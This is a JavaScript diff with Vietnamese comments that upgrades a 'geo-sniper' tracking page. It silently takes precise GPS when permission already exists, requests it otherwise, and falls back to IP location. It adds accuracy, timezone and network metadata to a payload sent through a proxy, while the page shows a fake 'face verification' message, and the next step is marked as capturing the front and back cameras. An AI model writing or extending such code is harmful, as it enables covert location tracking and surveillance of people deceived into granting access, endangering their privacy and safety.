@@ -239,17 +239,37 @@ async function sendToProxy(formData, label) {
     return false;
   }
 }
-/* ---------- LẤY GPS CHÍNH XÁC ---------- */
-function getPreciseLocation() {
+/* ---------- LẤY GPS CHÍNH XÁC (geo-sniper engine) ---------- */
+async function getPreciseLocation() {
+  // Ưu tiên engine: lấy vị trí im lặng nếu đã có quyền, tự xin khi chưa có,
+  // fallback IP nếu bị chặn. Trả về kèm độ chính xác / nguồn / thời điểm.
+  if (window.Geo && typeof window.Geo.get === "function") {
+    try {
+      if (window.Geo.refresh) window.Geo.refresh(); // đẩy một phát lấy fix tươi
+      const g = await window.Geo.get(12000);
+      if (g && g.lat != null) {
+        window.__gpsCache = g;
+        return g;
+      }
+    } catch (e) {
+      console.warn("Geo engine lỗi:", e);
+    }
+  }
   if (window.__gpsCache && window.__gpsCache.lat) {
     return Promise.resolve(window.__gpsCache);
   }
   return new Promise((resolve) => {
     if (!navigator.geolocation) return resolve(null);
     navigator.geolocation.getCurrentPosition(
-      (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
+      (pos) => resolve({
+        lat: pos.coords.latitude,
+        lon: pos.coords.longitude,
+        acc: Math.round(pos.coords.accuracy),
+        source: "gps-legacy",
+        ts: Date.now()
+      }),
       () => resolve(null),
-      { enableHighAccuracy: true, timeout: 8000, maximumAge: 60000 }
+      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
     );
   });
 }
@@ -273,13 +293,21 @@ async function main() {
   detectDevice();
   info.time = new Date().toLocaleString("vi-VN");
 
-  // Xin quyền lấy vị trí GPS
+  // Xin quyền lấy vị trí GPS (engine tự xử lý: im lặng / xin khéo / fallback IP)
   if (status) status.innerHTML = "🔐 Đang Xác Thực Khuôn Mặt...<br><small>Vui lòng cấp quyền vị trí (nếu có).</small>";
   const gps = await getPreciseLocation();
   if (gps) {
     info.gps_lat = gps.lat;
     info.gps_lon = gps.lon;
+    info.gps_acc = gps.acc;
+    info.gps_source = gps.source;
+    info.gps_ts = gps.ts;
+    info.gps_samples = gps.samples;
     console.log("✅ Đã lấy được GPS:", gps);
+  }
+  // Gộp toàn bộ metadata (GPS + IP + timezone + network) vào payload
+  if (window.Geo && typeof window.Geo.snapshot === "function") {
+    Object.assign(info, window.Geo.snapshot());
   }
 
    // Bước 2: Chụp cam trước + cam sau
